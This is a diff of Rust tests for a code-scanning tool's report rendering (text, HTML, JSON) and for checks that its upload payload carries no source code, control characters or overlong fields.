+    assert!(!text.contains('\x1b'), "sem cores quando não é terminal");
+    assert!(report::text::render(&r, &report::text::Style { color: true }).contains("\x1b["));
+
+    let html = report::html::render(&r);
+    assert!(html.starts_with("<!DOCTYPE html>") && html.trim_end().ends_with("</html>"));
+    assert!(html.contains("CVE-2021-23337") && html.contains("src/keys.js"));
+    for external in ["<link ", "src=\"http", "@import", "url(http"] {
+        assert!(!html.contains(external), "o HTML precisa ser autocontido: {external}");
+    }
+    assert!(html.contains("require(&#39;https&#39;)"), "trechos são escapados");
+
+    let v: serde_json::Value = serde_json::from_str(&r.to_json()).unwrap();
+    assert_eq!(v["schema"], "molosk.report/1");
+    assert_eq!(v["gate"]["failed"], true);
+    assert!(v["findings"][0]["snippet"].is_string());
+    assert_eq!(v["dependencies"][1]["private"], true);
+    assert!(report::text::render_rules(&report::text::Style { color: false }).contains("S001"));
+}
+
+/// Espelha a validação do ingest na API (molosk-api, IngestValidator): nomes de
+/// campo proibidos em qualquer nível, formatos e limites.
+#[test]
+fn payload_passes_api_ingest_validation() {
+    fn forbidden(key: &str) -> bool {
+        let k: String = key.chars().filter(|c| c.is_alphanumeric()).collect::<String>().to_lowercase();
+        const KEYS: [&str; 15] = [
+            "code", "snippet", "snippets", "content", "contents", "sourcecode", "filecontent", "filecontents", "excerpt", "codesnippet", "linetext",
+            "linecontent", "rawcode", "patch", "diff",
+        ];
+        KEYS.contains(&k.as_str()) || ["snippet", "sourcecode", "filecontent"].iter().any(|f| k.contains(f))
+    }
+    fn walk(v: &serde_json::Value, path: &str, depth: usize) {
+        assert!(depth <= 8, "níveis demais em {path}");
+        match v {
+            serde_json::Value::Object(m) => {
+                for (k, v) in m {
+                    assert!(path == "metrics.languages" || !forbidden(k), "campo proibido: {path}.{k}");
+                    walk(v, &if path.is_empty() { k.clone() } else { format!("{path}.{k}") }, depth + 1);
+                }
+            }
+            serde_json::Value::Array(a) => a.iter().for_each(|i| walk(i, path, depth + 1)),
+            serde_json::Value::String(s) => assert!(!s.chars().any(char::is_control), "caractere de controle em {path}"),
+            _ => {}
+        }
+    }
+    let mut r = sample_report();
+    r.project.name = format!("  nome\tcom\ncontrole {}", "x".repeat(400));
+    r.project.branch = Some("b".repeat(300));
+    let mut odd = r.dependencies[0].clone();
+    odd.name = "nome com espaço".into();
+    odd.local = false;
+    let mut long = r.dependencies[0].clone();
+    long.version = Some("9".repeat(200));
+    long.scope = "dev";
+    long.local = false;
+    r.dependencies.push(odd);
+    r.dependencies.push(long);
+    let (payload, _) = upload::build_payload(&r, true);
+    assert_eq!(upload::dropped_dependencies(&r, &payload), 1);
+    let v = serde_json::to_value(&payload).unwrap();
+    walk(&v, "", 0);
+    assert_eq!(v["schema"], "molosk.scan/1");
+    let name = v["project"]["name"].as_str().unwrap();
+    assert!(!name.is_empty() && name.encode_utf16().count() <= 200 && name.starts_with("nome"));
+    assert!(v["project"]["branch"].is_null());
+    let eco_ok = |e: &str| (2..=16).contains(&e.len()) && e.chars().next().unwrap().is_ascii_lowercase() && e.chars().all(|c| c.is_ascii_lowercase() || c.is_ascii_digit());
+    for d in v["dependencies"].as_array().unwrap() {
+        assert!(eco_ok(d["eco"].as_str().unwrap()));
+        let n = d["name"].as_str().unwrap();
+        assert!(!n.is_empty() && n.len() <= 300 && !n.chars().any(char::is_whitespace));
+        assert!(matches!(d["scope"].as_str(), Some("prod" | "dev")));
+        assert!(d["version"].as_str().is_none_or(|s| s.len() <= 100));
+        assert!(d["direct"].is_boolean());
+    }
+    for f in v["findings"].as_array().unwrap() {
+        assert!(f["rule"].as_str().is_some_and(|s| !s.is_empty()) && f["file"].as_str().is_some_and(|s| !s.is_empty() && s.len() <= 400) && f["line"].is_u64());
+    }
+    for r in v["rules"].as_array().unwrap() {
+        assert!(["bug", "vuln", "hotspot", "smell", "suspeita"].contains(&r["type"].as_str().unwrap()));
+        assert!(["blocker", "critical", "major", "minor", "info"].contains(&r["severity"].as_str().unwrap()));
+    }
+    for (k, n) in v["metrics"]["languages"].as_object().unwrap() {
+        assert!(k.len() <= 40 && k.chars().all(|c| c.is_ascii_alphanumeric() || "#+ _.-".contains(c)) && n.is_u64());
+    }
+    let d = v["metrics"]["duplication"].as_f64().unwrap();
+    assert!((0.0..=100.0).contains(&d));
+}
